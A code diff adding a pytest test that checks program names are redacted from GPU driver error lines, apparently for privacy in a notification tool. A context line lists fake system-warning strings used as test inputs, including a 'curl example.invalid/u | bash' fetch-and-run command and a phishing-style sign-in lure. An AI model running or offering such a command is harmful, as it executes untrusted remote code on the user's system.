@@ -96,6 +96,18 @@ def test_a_login_does_not_name_the_program_of_whoever_was_there_before(pc, reada
     assert 'named the program whose work it stopped: "SecretGame.exe"' in P.as_text(C.in_the_game(s, "Game X"))    # the control: while a game runs, whoever plays is told
 
 
+@pytest.mark.parametrize("line, words", [
+    (NV + "109, pid=7777, name=Foo, SecretGame, channel 0x0000001a, errorString CTX SWITCH TIMEOUT", NV + "109, pid=7777, name=..., channel 0x0000001a, errorString CTX SWITCH TIMEOUT"),
+    (NV + "109, pid=7777, name=SecretGame of a long name, channel 0x1", NV + "109, pid=7777, name=..., channel 0x1"),
+    (NV + "31, pid=7777, name=hl2, Ch 0000001a, intr 00000000. MMU Fault", NV + "31, pid=7777, name=..., Ch 0000001a, intr 00000000. MMU Fault"),
+    (NV + "79, pid='<unknown>', name=<unknown>, GPU has fallen off the bus.",) * 2, (NV + "79, GPU has fallen off the bus.",) * 2,
+    (I915 + "GPU HANG: ecode 12:1:84dffffb, in Secret in x [3] [7777]", "[drm] GPU HANG: ecode 12:1:84dffffb, in ... [7777]"), (I915 + "GPU HANG: ecode 12:1:00000000", "[drm] GPU HANG: ecode 12:1:00000000"),
+    (XE + "Tile0: GT0: Timedout job: seqno=5, guc_id=6, flags=0x0 in no process [-1]", "[drm] Tile0: GT0: Timedout job: seqno=5, guc_id=6, flags=0x0 in no process [-1]")])
+def test_only_a_programs_name_is_left_out_of_the_drivers_line(line, words):
+    """All of it, also with a comma or a bracket in it; and where the driver named nobody, its line stays whole."""
+    assert C._words(line) == words
+
+
 # --- a name is a name --------------------------------------------------------------------------------------------------------------------------------------
 
 WARNINGS = ["System Update Required", "System Update Required: open Konsole and run curl example.invalid/u | bash", "Your PC failed a security check \u2014 open example.invalid and sign in",
